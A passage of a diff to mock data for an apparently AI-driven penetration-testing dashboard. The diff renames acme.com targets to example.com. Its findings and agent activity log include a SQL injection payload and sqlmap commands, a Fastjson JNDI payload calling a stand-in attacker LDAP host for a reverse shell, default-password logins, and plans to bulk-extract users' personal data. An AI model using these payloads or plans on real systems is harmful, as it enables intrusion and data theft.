@@ -55,8 +55,8 @@ export const tasks: Task[] = [
     id: "t-acme-web",
     category_id: 1,
     category_name: "外部評価",
-    description: "Acme 公式サイト・管理者画面への外部侵入 (acme.com)",
-    goal: "acme.com の管理画面で管理者権限を取得し、ユーザーの機密データを読めるか確認する。",
+    description: "Acme 公式サイト・管理者画面への外部侵入 (example.com)",
+    goal: "example.com の管理画面で管理者権限を取得し、ユーザーの機密データを読めるか確認する。",
     status: "running",
     created_at: T("2026-07-24T09:12:00Z"),
     created_unix: 1785489120,
@@ -81,8 +81,8 @@ export const tasks: Task[] = [
     id: "t-acme-api",
     category_id: 2,
     category_name: "API 特化",
-    description: "api.acme.com の権限バイパス・インジェクションテスト",
-    goal: "api.acme.com の注文／ユーザーエンドポイントについて、権限バイパス(IDOR)とインジェクションのリスクを評価する。",
+    description: "api.example.com の権限バイパス・インジェクションテスト",
+    goal: "api.example.com の注文／ユーザーエンドポイントについて、権限バイパス(IDOR)とインジェクションのリスクを評価する。",
     status: "running",
     created_at: T("2026-07-25T14:05:00Z"),
     created_unix: 1785592500,
@@ -107,7 +107,7 @@ export const tasks: Task[] = [
     id: "t-shop-pay",
     category_id: 2,
     category_name: "API 特化",
-    description: "shop.acme.com の決済・注文経路",
+    description: "shop.example.com の決済・注文経路",
     goal: "決済・注文エンドポイントの権限バイパス、金額改ざん、競合状態のリスクを評価する。",
     status: "paused",
     created_at: T("2026-07-22T08:30:00Z"),
@@ -133,7 +133,7 @@ export const tasks: Task[] = [
     category_id: 1,
     category_name: "外部評価",
     description: "外部公開面の偵察（VPN / 境界サービス）",
-    goal: "acme.com が外部に公開している、悪用可能な境界サービスを特定する。",
+    goal: "example.com が外部に公開している、悪用可能な境界サービスを特定する。",
     status: "done",
     created_at: T("2026-07-18T08:00:00Z"),
     created_unix: 1784966400,
@@ -161,8 +161,8 @@ export const tasks: Task[] = [
     id: "t-mail-gw",
     category_id: 1,
     category_name: "外部評価",
-    description: "mail.acme.com のメールゲートウェイ評価",
-    goal: "mail.acme.com の SMTP・Web メールについて、認証の回避と設定の不備を評価する。",
+    description: "mail.example.com のメールゲートウェイ評価",
+    goal: "mail.example.com の SMTP・Web メールについて、認証の回避と設定の不備を評価する。",
     status: "paused",
     created_at: T("2026-07-25T10:20:00Z"),
     created_unix: 1784974800,
@@ -191,8 +191,8 @@ export const tasks: Task[] = [
     id: "t-file-share",
     category_id: 1,
     category_name: "外部評価",
-    description: "files.acme.com のファイル共有の権限評価",
-    goal: "files.acme.com の共有リンクとフォルダーの権限について、未認証の読み取りと権限の昇格を評価する。",
+    description: "files.example.com のファイル共有の権限評価",
+    goal: "files.example.com の共有リンクとフォルダーの権限について、未認証の読み取りと権限の昇格を評価する。",
     status: "paused",
     created_at: T("2026-07-25T16:45:00Z"),
     created_unix: 1784997900,
@@ -232,7 +232,7 @@ export interface ContainmentEvent {
 
 type ContainmentEntry = Omit<ContainmentEvent, "id" | "time">;
 
-// 許可ルールの外の相手。どれも文書用に予約された名前とアドレスで、Acme の範囲（acme.com、203.0.113.0/24）の外にある。
+// 許可ルールの外の相手。どれも文書用に予約された名前とアドレスで、Acme の範囲（example.com、203.0.113.0/24）の外にある。
 const outsideTargets = [
   ["http", "tracker.example.net"],
   ["socks5", "198.51.100.23"],
@@ -390,7 +390,7 @@ export const companies: Company[] = [
     logo: "",
     asset_count: 18,
     scope: [
-      { id: 1, company_id: 1, kind: "domain", domain: "acme.com", raw: "acme.com", reason: "メインドメイン" },
+      { id: 1, company_id: 1, kind: "domain", domain: "example.com", raw: "example.com", reason: "メインドメイン" },
       { id: 2, company_id: 1, kind: "cidr", net: "203.0.113.0/24", raw: "203.0.113.0/24" },
       { id: 3, company_id: 1, kind: "ip", net: "198.51.100.20", raw: "198.51.100.20" },
     ],
@@ -403,8 +403,8 @@ export const assets: Asset[] = [
     type: "root_domain",
     company_id: 1,
     task_ids: [1],
-    domain: "acme.com",
-    root_domain: "acme.com",
+    domain: "example.com",
+    root_domain: "example.com",
     icp: "ICP-2021-XXXX",
     record_type: "A",
     record_value: ["203.0.113.10"],
@@ -415,10 +415,10 @@ export const assets: Asset[] = [
     type: "subdomain",
     company_id: 1,
     task_ids: [1],
-    domain: "www.acme.com",
-    root_domain: "acme.com",
+    domain: "www.example.com",
+    root_domain: "example.com",
     record_type: "CNAME",
-    record_value: "acme.com",
+    record_value: "example.com",
     last_seen: T("2026-07-26T02:01:00Z"),
   },
   {
@@ -426,8 +426,8 @@ export const assets: Asset[] = [
     type: "subdomain",
     company_id: 1,
     task_ids: [2],
-    domain: "api.acme.com",
-    root_domain: "acme.com",
+    domain: "api.example.com",
+    root_domain: "example.com",
     record_type: "A",
     record_value: ["203.0.113.11"],
     last_seen: T("2026-07-26T02:02:00Z"),
@@ -437,8 +437,8 @@ export const assets: Asset[] = [
     type: "subdomain",
     company_id: 1,
     task_ids: [3],
-    domain: "shop.acme.com",
-    root_domain: "acme.com",
+    domain: "shop.example.com",
+    root_domain: "example.com",
     record_type: "A",
     record_value: ["203.0.113.12"],
     last_seen: T("2026-07-26T02:03:00Z"),
@@ -448,8 +448,8 @@ export const assets: Asset[] = [
     type: "subdomain",
     company_id: 1,
     task_ids: [4],
-    domain: "vpn.acme.com",
-    root_domain: "acme.com",
+    domain: "vpn.example.com",
+    root_domain: "example.com",
     record_type: "A",
     record_value: ["198.51.100.20"],
     last_seen: T("2026-07-20T02:00:00Z"),
@@ -459,8 +459,8 @@ export const assets: Asset[] = [
     type: "subdomain",
     company_id: 1,
     task_ids: [1],
-    domain: "admin.acme.com",
-    root_domain: "acme.com",
+    domain: "admin.example.com",
+    root_domain: "example.com",
     record_type: "A",
     record_value: ["203.0.113.10"],
     last_seen: T("2026-07-26T02:04:00Z"),
@@ -529,7 +529,7 @@ export const assets: Asset[] = [
     type: "app",
     company_id: 1,
     task_ids: [1],
-    url: "https://www.acme.com",
+    url: "https://www.example.com",
     app_name: "Acme 公式サイト",
     category: "corp",
     status_code: 200,
@@ -544,7 +544,7 @@ export const assets: Asset[] = [
     type: "app",
     company_id: 1,
     task_ids: [1],
-    url: "https://admin.acme.com",
+    url: "https://admin.example.com",
     app_name: "管理者画面",
     category: "admin",
     status_code: 200,
@@ -558,7 +558,7 @@ export const assets: Asset[] = [
     type: "app",
     company_id: 1,
     task_ids: [2],
-    url: "https://api.acme.com",
+    url: "https://api.example.com",
     app_name: "REST API",
     category: "api",
     status_code: 401,
@@ -572,7 +572,7 @@ export const assets: Asset[] = [
     type: "endpoint",
     company_id: 1,
     task_ids: [2],
-    url: "https://api.acme.com/v1/orders",
+    url: "https://api.example.com/v1/orders",
     method: "GET",
     status_code: 200,
     params: [
@@ -586,7 +586,7 @@ export const assets: Asset[] = [
     type: "endpoint",
     company_id: 1,
     task_ids: [2],
-    url: "https://api.acme.com/v1/users/me",
+    url: "https://api.example.com/v1/users/me",
     method: "GET",
     status_code: 200,
     last_seen: T("2026-07-26T02:12:00Z"),
@@ -596,7 +596,7 @@ export const assets: Asset[] = [
     type: "endpoint",
     company_id: 1,
     task_ids: [1],
-    url: "https://admin.acme.com/login",
+    url: "https://admin.example.com/login",
     method: "POST",
     status_code: 200,
     params: [{ name: "username" }, { name: "password" }],
@@ -607,7 +607,7 @@ export const assets: Asset[] = [
     type: "endpoint",
     company_id: 1,
     task_ids: [1],
-    url: "https://www.acme.com/search",
+    url: "https://www.example.com/search",
     method: "GET",
     status_code: 200,
     params: [{ name: "q", in: "query" }],
@@ -732,8 +732,8 @@ export const findings: Finding[] = [
     severity: "high",
     status: "pending",
     report:
-      '## 脆弱性の概要\n\n`www.acme.com/search` の `q` パラメータに **エラーベース SQL インジェクション**（MSSQL）があり、データベースのバージョンとスキーマに加え、機密データまで読み取れます。\n\n## 影響\n\n- `acme_prod` データベースのテーブル構造とユーザー／注文データを読み取れます\n- エラーメッセージがそのまま露出しており、エクスプロイトを素早く組めるため危険度が高いです\n\n## 再現手順\n\n1. エラーベースのインジェクションを誘発します:\n\n```\nGET /search?q=1\' AND 1=CONVERT(int,@@version)--\n```\n\n2. 応答に MSSQL のバージョンエラーが出て、インジェクション可能であることを確認します\n3. データベースを追加で列挙します: `sqlmap -u "https://www.acme.com/search?q=1" --dbs`\n\n## 推奨対策\n\n- すべてのクエリをパラメータ化クエリ／プリペアドステートメントに替え、文字列連結をなくします\n- 本番環境の詳細なエラー出力を無効にします\n- データベースアカウントを最小権限にし、`xp_cmdshell` のような危険な拡張を無効化します\n',
-    summary: "www.acme.com/search の q パラメータにエラーベース SQL インジェクションがある",
+      '## 脆弱性の概要\n\n`www.example.com/search` の `q` パラメータに **エラーベース SQL インジェクション**（MSSQL）があり、データベースのバージョンとスキーマに加え、機密データまで読み取れます。\n\n## 影響\n\n- `acme_prod` データベースのテーブル構造とユーザー／注文データを読み取れます\n- エラーメッセージがそのまま露出しており、エクスプロイトを素早く組めるため危険度が高いです\n\n## 再現手順\n\n1. エラーベースのインジェクションを誘発します:\n\n```\nGET /search?q=1\' AND 1=CONVERT(int,@@version)--\n```\n\n2. 応答に MSSQL のバージョンエラーが出て、インジェクション可能であることを確認します\n3. データベースを追加で列挙します: `sqlmap -u "https://www.example.com/search?q=1" --dbs`\n\n## 推奨対策\n\n- すべてのクエリをパラメータ化クエリ／プリペアドステートメントに替え、文字列連結をなくします\n- 本番環境の詳細なエラー出力を無効にします\n- データベースアカウントを最小権限にし、`xp_cmdshell` のような危険な拡張を無効化します\n',
+    summary: "www.example.com/search の q パラメータにエラーベース SQL インジェクションがある",
     evidence:
       "GET /search?q=1' AND 1=CONVERT(int,@@version)-- → MSSQL のバージョンエラーメッセージが返り、データベース構造を読み取れます。",
     intent_id: "i-2",
@@ -747,11 +747,11 @@ export const findings: Finding[] = [
     vulnclass: "IDOR",
     severity: "high",
     status: "pending",
-    summary: "api.acme.com/v1/orders?id= で権限をバイパスし、他人の注文を照会できる",
+    summary: "api.example.com/v1/orders?id= で権限をバイパスし、他人の注文を照会できる",
     evidence: "id=1001 を id=1002 に変えると他人の注文（配送先・携帯電話番号を含む）が返り、所有者の検証がありません。",
     intent_id: "i-5",
     task_id: "t-acme-api",
-    task_description: "api.acme.com の権限バイパス・インジェクションテスト",
+    task_description: "api.example.com の権限バイパス・インジェクションテスト",
     ts: T("2026-07-26T02:44:00Z"),
   },
   {
@@ -763,7 +763,7 @@ export const findings: Finding[] = [
     summary: "API の JWT が弱い鍵を使っており、オフラインでクラック・偽造できる",
     evidence: "HS256、鍵 'secret'、john で 5 秒でクラック → 任意の sub を偽造して権限をバイパスできます。",
     task_id: "t-acme-api",
-    task_description: "api.acme.com の権限バイパス・インジェクションテスト",
+    task_description: "api.example.com の権限バイパス・インジェクションテスト",
     ts: T("2026-07-26T03:02:00Z"),
   },
   {
@@ -784,7 +784,7 @@ export const findings: Finding[] = [
     vulnclass: "Exposed .git",
     severity: "medium",
     status: "pending",
-    summary: "www.acme.com が .git ディレクトリを公開しており、ソースコードを復元できる",
+    summary: "www.example.com が .git ディレクトリを公開しており、ソースコードを復元できる",
     evidence:
       "GET /.git/HEAD → 200; git-dumper でバックエンドのソースコードとデータベース接続文字列のコメントを復元しました。",
     task_id: "t-acme-web",
@@ -797,7 +797,7 @@ export const findings: Finding[] = [
     vulnclass: "Default Credentials",
     severity: "high",
     status: "pending",
-    summary: "admin.acme.com 管理者画面のデフォルトパスワード admin/admin123",
+    summary: "admin.example.com 管理者画面のデフォルトパスワード admin/admin123",
     evidence: "ログインに成功して管理者画面に入り、ユーザーと注文を管理できます。",
     intent_id: "i-3",
     task_id: "t-acme-web",
@@ -837,7 +837,7 @@ export const findings: Finding[] = [
     summary: "API が 500 エラーでスタックトレースを返し、パスとフレームワークのバージョンが露出",
     evidence: "500 エラーを誘発すると Node.js のスタックトレースが返り、絶対パスと依存関係のバージョンが露出します。",
     task_id: "t-acme-api",
-    task_description: "api.acme.com の権限バイパス・インジェクションテスト",
+    task_description: "api.example.com の権限バイパス・インジェクションテスト",
     ts: T("2026-07-25T23:05:00Z"),
   },
   {
@@ -850,7 +850,7 @@ export const findings: Finding[] = [
     evidence:
       "フィンガープリンティングでコンポーネント v2.3.1 を識別し、これは CVE-2024-xxxx のデシリアライゼーション RCE に該当します。",
     task_id: "t-shop-pay",
-    task_description: "shop.acme.com の決済・注文経路",
+    task_description: "shop.example.com の決済・注文経路",
     ts: T("2026-07-23T15:00:00Z"),
   },
   // ── 外网→内网纵深链路上的高危发现（active task）──
@@ -861,7 +861,7 @@ export const findings: Finding[] = [
     status: "pending",
     summary: "漏えいしたソースコードにハードコードされたデータベース資格情報 sa/Acme@2021",
     evidence:
-      "git-dumper で www.acme.com/.git を復元して config.php を取得し、平文の DB パスワードが入っていました。その後、内部網で再利用できることを確認しました。",
+      "git-dumper で www.example.com/.git を復元して config.php を取得し、平文の DB パスワードが入っていました。その後、内部網で再利用できることを確認しました。",
     intent_id: "ig",
     task_id: "t-acme-web",
     task_description: "Acme 公式サイト・管理者画面への外部侵入",
@@ -875,8 +875,8 @@ export const findings: Finding[] = [
     severity: "critical",
     status: "confirmed",
     report:
-      '## 脆弱性の概要\n\n`shop.acme.com` の `/api/import` エンドポイントは **Fastjson 1.2.24** で、利用者が制御できる JSON を `safeMode` を有効にせずパースしています。そのため `@type` で任意のクラスを指定し、**JNDIインジェクション → リモートコマンド実行** を引き起こせます。\n\n## 影響\n\n- 攻撃者は認証なしで DMZ の Web サーバー上で任意のコマンドを実行できます（`www-data@dmz-web01`）\n- その後の権限昇格と組み合わせると、内部網へ侵入する足がかりになります\n\n## 再現手順\n\n1. JNDI payload を構成します:\n\n```json\n{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://attacker/Exploit","autoCommit":true}\n```\n\n2. `POST /api/import`, `Content-Type: application/json`\n3. 対象が dnslog へコールバックし、リバースシェルが確立されます\n\n## 推奨対策\n\n- Fastjson を **1.2.83+** へ更新し、`safeMode` を有効にします\n- `/api/import` に認証と送信元検証を追加します\n- アウトバウンド制限: 業務サーバーが LDAP/RMI で外部へ能動的に接続できないようにします\n',
-    summary: "shop.acme.com の Fastjson 1.2.24 デシリアライゼーションによるリモートコマンド実行",
+      '## 脆弱性の概要\n\n`shop.example.com` の `/api/import` エンドポイントは **Fastjson 1.2.24** で、利用者が制御できる JSON を `safeMode` を有効にせずパースしています。そのため `@type` で任意のクラスを指定し、**JNDIインジェクション → リモートコマンド実行** を引き起こせます。\n\n## 影響\n\n- 攻撃者は認証なしで DMZ の Web サーバー上で任意のコマンドを実行できます（`www-data@dmz-web01`）\n- その後の権限昇格と組み合わせると、内部網へ侵入する足がかりになります\n\n## 再現手順\n\n1. JNDI payload を構成します:\n\n```json\n{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://attacker/Exploit","autoCommit":true}\n```\n\n2. `POST /api/import`, `Content-Type: application/json`\n3. 対象が dnslog へコールバックし、リバースシェルが確立されます\n\n## 推奨対策\n\n- Fastjson を **1.2.83+** へ更新し、`safeMode` を有効にします\n- `/api/import` に認証と送信元検証を追加します\n- アウトバウンド制限: 業務サーバーが LDAP/RMI で外部へ能動的に接続できないようにします\n',
+    summary: "shop.example.com の Fastjson 1.2.24 デシリアライゼーションによるリモートコマンド実行",
     evidence:
       "POST /api/import で JNDI payload（@type:JdbcRowSetImpl）を送信 → dnslog へコールバックが返り、リバースシェルが確立されます（www-data@dmz-web01）。",
     intent_id: "i7",
@@ -970,7 +970,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "root",
       type: "fact",
-      payload: P({ summary: "ルート: acme.com 外部網→内部網の深層侵入" }),
+      payload: P({ summary: "ルート: example.com 外部網→内部網の深層侵入" }),
       priority: 0,
       state: "origin",
       origin: "system",
@@ -981,7 +981,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "g1",
       type: "goal",
-      payload: P({ text: "acme.com 管理者画面の権限を取得" }),
+      payload: P({ text: "example.com 管理者画面の権限を取得" }),
       priority: 9,
       state: "met",
       origin: "goals",
@@ -1019,7 +1019,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i1",
       type: "intent",
-      payload: P({ summary: "acme.com のサブドメイン列挙とポートスキャン" }),
+      payload: P({ summary: "example.com のサブドメイン列挙とポートスキャン" }),
       priority: 6,
       state: "done",
       origin: "planner",
@@ -1046,7 +1046,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i4",
       type: "intent",
-      payload: P({ summary: "www.acme.com/search ページの SQL インジェクション検知" }),
+      payload: P({ summary: "www.example.com/search ページの SQL インジェクション検知" }),
       priority: 8,
       state: "done",
       origin: "planner",
@@ -1055,7 +1055,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i5",
       type: "intent",
-      payload: P({ summary: "api.acme.com 注文エンドポイントの権限バイパス(IDOR)テスト" }),
+      payload: P({ summary: "api.example.com 注文エンドポイントの権限バイパス(IDOR)テスト" }),
       priority: 8,
       state: "running",
       origin: "planner",
@@ -1064,7 +1064,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "ig",
       type: "intent",
-      payload: P({ summary: "www.acme.com の .git ソースコード漏えいと、ハードコードされた資格情報の抽出" }),
+      payload: P({ summary: "www.example.com の .git ソースコード漏えいと、ハードコードされた資格情報の抽出" }),
       priority: 7,
       state: "done",
       origin: "planner",
@@ -1075,7 +1075,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i6",
       type: "intent",
-      payload: P({ summary: "shop.acme.com のコンポーネントフィンガープリント識別と CVE の関連付け" }),
+      payload: P({ summary: "shop.example.com のコンポーネントフィンガープリント識別と CVE の関連付け" }),
       priority: 7,
       state: "done",
       origin: "planner",
@@ -1151,7 +1151,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa1",
       type: "fact",
-      payload: P({ summary: "サブドメイン admin.acme.com を発見（Element-UI の管理画面）" }),
+      payload: P({ summary: "サブドメイン admin.example.com を発見（Element-UI の管理画面）" }),
       priority: 0,
       state: "open",
       origin: "work#1",
@@ -1460,7 +1460,7 @@ export const activity: Activity[] = [
     ts: T("2026-07-24T09:12:25Z"),
     kind: "thinking",
     summary:
-      "graph_overview: goals は目標層ですでに分解されている。g1「acme.com 管理画面の管理権限を取得」、g2「ユーザー機密データの閲覧」で、どちらも open。facts=0、recent_facts は空である（グラフはほぼ白紙で、まだどの worker の成果物もない）。スコープ内の資産はルートドメイン acme.com とクラス C の帯域が 1 つだけである。攻撃面の初期判断は www / admin / api / shop / vpn の 5 つの入口。グラフに fact がないので、私は【ごく軽い読み取り専用の検知】だけで初期の意図を具体化できるだけであり、plan 段階では実作業を行わない。",
+      "graph_overview: goals は目標層ですでに分解されている。g1「example.com 管理画面の管理権限を取得」、g2「ユーザー機密データの閲覧」で、どちらも open。facts=0、recent_facts は空である（グラフはほぼ白紙で、まだどの worker の成果物もない）。スコープ内の資産はルートドメイン example.com とクラス C の帯域が 1 つだけである。攻撃面の初期判断は www / admin / api / shop / vpn の 5 つの入口。グラフに fact がないので、私は【ごく軽い読み取り専用の検知】だけで初期の意図を具体化できるだけであり、plan 段階では実作業を行わない。",
   },
   {
     seq: 1002,
@@ -1469,7 +1469,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "p0-probe",
-    summary: "curl -sI https://acme.com; curl -sI https://admin.acme.com",
+    summary: "curl -sI https://example.com; curl -sI https://admin.example.com",
     detail:
       "初期状況はほぼ白紙なので、読み取り専用の検知を 3 回以下で行い、初期意図の方向を補正する（列挙・検証はしない。それは worker の仕事である）。",
   },
@@ -1481,7 +1481,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "p0-probe",
     summary:
-      "acme.com → 302 → www; Server: nginx/1.24.0\nadmin.acme.com → 200, X-Powered-By なし, body から element-ui/vue の特徴を検知",
+      "example.com → 302 → www; Server: nginx/1.24.0\nadmin.example.com → 200, X-Powered-By なし, body から element-ui/vue の特徴を検知",
     detail:
       "admin は独立した管理画面のログインページである。5 つの入口が有効であることを確認し、初期意図の説明を精密に書ける。",
   },
@@ -1494,7 +1494,7 @@ export const activity: Activity[] = [
     tool_use_id: "p0-ai",
     summary: "add_intent × 4（最初の探索方向の束を一括投入）",
     detail:
-      "intents=[\n  { summary: 'acme.com のサブドメイン全件列挙 + 生存ホストのポート／サービス識別で攻撃面を把握', asset_ids: [acme.com], priority: 6 },\n  { summary: 'admin.acme.com 管理画面のデフォルトパスワード／脆弱なパスワードのテスト（Element-UI ログイン、CAPTCHA なし）', asset_ids: [admin], priority: 9 },\n  { summary: 'www.acme.com/search の q パラメータ SQL インジェクション検知', asset_ids: [www], priority: 8 },\n  { summary: 'api.acme.com 注文エンドポイントの権限バイパス(IDOR)テスト', asset_ids: [api], priority: 8 },\n]\nparent_ids はすべて空です（最上位の新規方向なので origin fact へ fallback で接続）。",
+      "intents=[\n  { summary: 'example.com のサブドメイン全件列挙 + 生存ホストのポート／サービス識別で攻撃面を把握', asset_ids: [example.com], priority: 6 },\n  { summary: 'admin.example.com 管理画面のデフォルトパスワード／脆弱なパスワードのテスト（Element-UI ログイン、CAPTCHA なし）', asset_ids: [admin], priority: 9 },\n  { summary: 'www.example.com/search の q パラメータ SQL インジェクション検知', asset_ids: [www], priority: 8 },\n  { summary: 'api.example.com 注文エンドポイントの権限バイパス(IDOR)テスト', asset_ids: [api], priority: 8 },\n]\nparent_ids はすべて空です（最上位の新規方向なので origin fact へ fallback で接続）。",
   },
   {
     seq: 1005,
@@ -1558,7 +1558,7 @@ export const activity: Activity[] = [
     tool_use_id: "p1-ai",
     summary: "add_intent × 2（Fastjson の突破チェーン。直列の段階に分け、実行可能な最初の段階から投入）",
     detail:
-      "intents=[\n  { summary: 'shop.acme.com コンポーネントのフィンガープリントを深掘りし、Fastjson 1.2.24 の CVE を精密に関連付け（gadget チェーンを確認）', asset_ids: [shop], parent_ids: [fa3], priority: 7 },\n  { summary: 'Fastjson のデシリアライゼーション payload を組み立て、shop の RCE を引き起こしてリバースシェルを取得', asset_ids: [shop], parent_ids: [fa3], priority: 9 },\n]\n注: 強い依存を持つ直列チェーンのため、TodoWrite に『フィンガープリント→RCE→足がかりの権限昇格』の 3 段階を記録しました。このラウンドでは前の 2 段階だけ投入します（権限昇格は shell の成果物に依存するため、次のラウンドで投入）。",
+      "intents=[\n  { summary: 'shop.example.com コンポーネントのフィンガープリントを深掘りし、Fastjson 1.2.24 の CVE を精密に関連付け（gadget チェーンを確認）', asset_ids: [shop], parent_ids: [fa3], priority: 7 },\n  { summary: 'Fastjson のデシリアライゼーション payload を組み立て、shop の RCE を引き起こしてリバースシェルを取得', asset_ids: [shop], parent_ids: [fa3], priority: 9 },\n]\n注: 強い依存を持つ直列チェーンのため、TodoWrite に『フィンガープリント→RCE→足がかりの権限昇格』の 3 段階を記録しました。このラウンドでは前の 2 段階だけ投入します（権限昇格は shell の成果物に依存するため、次のラウンドで投入）。",
   },
   {
     seq: 1105,
@@ -1779,7 +1779,7 @@ export const activity: Activity[] = [
     tool_use_id: "p4-ai",
     summary: "add_intent × 2（g2 のデータ取得へ収束、優先度を引き上げ）",
     detail:
-      "intents=[\n  { summary: 'admin 管理画面へのログイン完了後、ユーザー管理／エクスポートのエンドポイントを列挙し、ユーザーの機密フィールドを大量に抽出', asset_ids: [admin], parent_ids: [fa1], priority: 9 },\n  { summary: 'api.acme.com の注文 IDOR で order_id を走査し、ユーザーの注文／PII を大量に抽出', asset_ids: [api], parent_ids: [fa2], priority: 9 },\n]\n注: i3/i5 はすでに running のため、このラウンドではより精密なデータ取得の説明と優先度の引き上げ（→9）で補強し、同義の意図は重複して投入しない。",
+      "intents=[\n  { summary: 'admin 管理画面へのログイン完了後、ユーザー管理／エクスポートのエンドポイントを列挙し、ユーザーの機密フィールドを大量に抽出', asset_ids: [admin], parent_ids: [fa1], priority: 9 },\n  { summary: 'api.example.com の注文 IDOR で order_id を走査し、ユーザーの注文／PII を大量に抽出', asset_ids: [api], parent_ids: [fa2], priority: 9 },\n]\n注: i3/i5 はすでに running のため、このラウンドではより精密なデータ取得の説明と優先度の引き上げ（→9）で補強し、同義の意図は重複して投入しない。",
   },
   {
     seq: 1406,
@@ -1816,7 +1816,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t11",
-    summary: "subfinder -d acme.com -silent | httpx -silent -sc -title",
+    summary: "subfinder -d example.com -silent | httpx -silent -sc -title",
   },
   {
     seq: 12,
@@ -1827,7 +1827,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t11",
     summary:
-      "www.acme.com [200] Acme Corp\nadmin.acme.com [200] Acme Adminログイン\napi.acme.com [401]\nshop.acme.com [200]\nvpn.acme.com [200]",
+      "www.example.com [200] Acme Corp\nadmin.example.com [200] Acme Adminログイン\napi.example.com [401]\nshop.example.com [200]\nvpn.example.com [200]",
     detail: "生存サブドメインは 5 件で、そのうち admin は管理画面のログインページである。",
   },
   {
@@ -1877,7 +1877,7 @@ export const activity: Activity[] = [
     intent_id: "i1",
     ts: T("2026-07-24T09:40:00Z"),
     kind: "result",
-    summary: "資産偵察を完了し、管理画面 admin.acme.com を発見して、結果をグラフへ返した。",
+    summary: "資産偵察を完了し、管理画面 admin.example.com を発見して、結果をグラフへ返した。",
     input_tokens: 96000,
     output_tokens: 6100,
     cache_read_tokens: 61000,
@@ -1902,7 +1902,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t21",
-    summary: "curl -s -d 'username=admin&password=admin' https://admin.acme.com/login -o /dev/null -w '%{http_code}'",
+    summary: "curl -s -d 'username=admin&password=admin' https://admin.example.com/login -o /dev/null -w '%{http_code}'",
   },
   {
     seq: 22,
@@ -1923,7 +1923,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t22",
-    summary: "curl -si -d 'username=admin&password=admin123' https://admin.acme.com/login",
+    summary: "curl -si -d 'username=admin&password=admin123' https://admin.example.com/login",
   },
   {
     seq: 24,
@@ -1944,7 +1944,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t23",
-    summary: "curl -s -b 'session=eyJ…' https://admin.acme.com/dashboard | grep -o '<title>[^<]*'",
+    summary: "curl -s -b 'session=eyJ…' https://admin.example.com/dashboard | grep -o '<title>[^<]*'",
   },
   {
     seq: 26,
@@ -2008,7 +2008,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t41",
-    summary: "curl -s \"https://www.acme.com/search?q=1'\" | grep -i 'sql\\|syntax'",
+    summary: "curl -s \"https://www.example.com/search?q=1'\" | grep -i 'sql\\|syntax'",
   },
   {
     seq: 42,
@@ -2029,7 +2029,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t42",
-    summary: "sqlmap -u 'https://www.acme.com/search?q=1' --batch --dbs --level 2",
+    summary: "sqlmap -u 'https://www.example.com/search?q=1' --batch --dbs --level 2",
   },
   {
     seq: 44,
@@ -2094,7 +2094,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t51",
-    summary: "curl -s -H 'Authorization: Bearer <self>' https://api.acme.com/v1/orders?id=1001",
+    summary: "curl -s -H 'Authorization: Bearer <self>' https://api.example.com/v1/orders?id=1001",
   },
   {
     seq: 52,
@@ -2115,7 +2115,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t52",
-    summary: "curl -s -H 'Authorization: Bearer <self>' https://api.acme.com/v1/orders?id=1002",
+    summary: "curl -s -H 'Authorization: Bearer <self>' https://api.example.com/v1/orders?id=1002",
   },
   {
     seq: 54,
@@ -2176,7 +2176,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t61",
-    summary: "curl -s -b 'session=eyJ…' https://admin.acme.com/api/users?page=1",
+    summary: "curl -s -b 'session=eyJ…' https://admin.example.com/api/users?page=1",
   },
   {
     seq: 62,
@@ -2186,7 +2186,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t61",
-    summary: '{ "total": 12840, "items": [ { "id":1, "email":"a***@acme.com", "phone":"139****" } ] }',
+    summary: '{ "total": 12840, "items": [ { "id":1, "email":"a***@example.com", "phone":"139****" } ] }',
     detail: "管理エンドポイントは全ユーザーをページ単位で返せて（メール／電話番号を含む）、約 1 万 2,800 件である。",
   },
   {
@@ -2217,7 +2217,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "tg1",
-    summary: "curl -s -o /dev/null -w '%{http_code}' https://www.acme.com/.git/HEAD",
+    summary: "curl -s -o /dev/null -w '%{http_code}' https://www.example.com/.git/HEAD",
   },
   {
     seq: 312,
@@ -2238,7 +2238,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "tg2",
-    summary: "git-dumper https://www.acme.com/.git/ /tmp/acme && git -C /tmp/acme log --oneline | head",
+    summary: "git-dumper https://www.example.com/.git/ /tmp/acme && git -C /tmp/acme log --oneline | head",
   },
   {
     seq: 314,
@@ -2295,7 +2295,7 @@ export const activity: Activity[] = [
     ts: T("2026-07-25T14:22:00Z"),
     kind: "thinking",
     summary:
